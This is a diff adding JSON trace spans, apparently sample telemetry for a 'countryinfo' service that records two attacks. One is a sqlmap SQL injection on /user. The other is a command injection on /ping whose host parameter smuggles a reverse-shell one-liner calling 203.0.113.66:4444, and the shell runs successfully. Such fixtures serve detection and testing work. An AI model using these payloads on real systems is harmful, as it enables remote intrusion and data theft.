@@ -1,0 +1,89 @@
+[
+ {
+  "traceId": "41a91cc25ec5659c4b7457b2cee7537f",
+  "id": "8312b9d366245765",
+  "name": "get /user",
+  "timestamp": 1797495014000000,
+  "duration": 18000,
+  "localEndpoint": {
+   "serviceName": "countryinfo",
+   "ipv4": "10.244.1.23",
+   "port": 8080
+  },
+  "tags": {
+   "http.request.method": "GET",
+   "url.path": "/user",
+   "url.query": "name=' OR '1'='1",
+   "client.address": "203.0.113.66",
+   "user_agent.original": "sqlmap/1.9#stable (https://sqlmap.org)",
+   "http.response.status_code": "500",
+   "error": "500"
+  },
+  "kind": "SERVER",
+  "remoteEndpoint": {
+   "ipv4": "203.0.113.66"
+  }
+ },
+ {
+  "traceId": "41a91cc25ec5659c4b7457b2cee7537f",
+  "id": "5647e6fcc90d154d",
+  "name": "select countryinfo",
+  "timestamp": 1797495014002000,
+  "duration": 6000,
+  "localEndpoint": {
+   "serviceName": "countryinfo",
+   "ipv4": "10.244.1.23",
+   "port": 8080
+  },
+  "tags": {
+   "db.system.name": "sqlite",
+   "db.query.text": "SELECT * FROM users WHERE name = '' OR '1'='1'",
+   "error.type": "sqlite3.OperationalError",
+   "error": "sqlite3.OperationalError"
+  },
+  "kind": "CLIENT",
+  "parentId": "8312b9d366245765"
+ },
+ {
+  "traceId": "545a70019936cf88744185133577a965",
+  "id": "0328c63a0b154f9e",
+  "name": "get /ping",
+  "timestamp": 1797495125000000,
+  "duration": 1200000,
+  "localEndpoint": {
+   "serviceName": "countryinfo",
+   "ipv4": "10.244.1.23",
+   "port": 8080
+  },
+  "tags": {
+   "http.request.method": "GET",
+   "url.path": "/ping",
+   "url.query": "host=127.0.0.1;sh -i >& /dev/tcp/203.0.113.66/4444 0>&1",
+   "client.address": "203.0.113.66",
+   "user_agent.original": "curl/8.11.0",
+   "http.response.status_code": "200"
+  },
+  "kind": "SERVER",
+  "remoteEndpoint": {
+   "ipv4": "203.0.113.66"
+  }
+ },
+ {
+  "traceId": "545a70019936cf88744185133577a965",
+  "id": "356324ceff8bcd8f",
+  "name": "exec ping",
+  "timestamp": 1797495125003000,
+  "duration": 1190000,
+  "localEndpoint": {
+   "serviceName": "countryinfo",
+   "ipv4": "10.244.1.23",
+   "port": 8080
+  },
+  "tags": {
+   "process.executable.name": "sh",
+   "process.command_line": "ping -c 1 127.0.0.1;sh -i >& /dev/tcp/203.0.113.66/4444 0>&1",
+   "process.exit.code": "0"
+  },
+  "parentId": "0328c63a0b154f9e"
+ }
+]
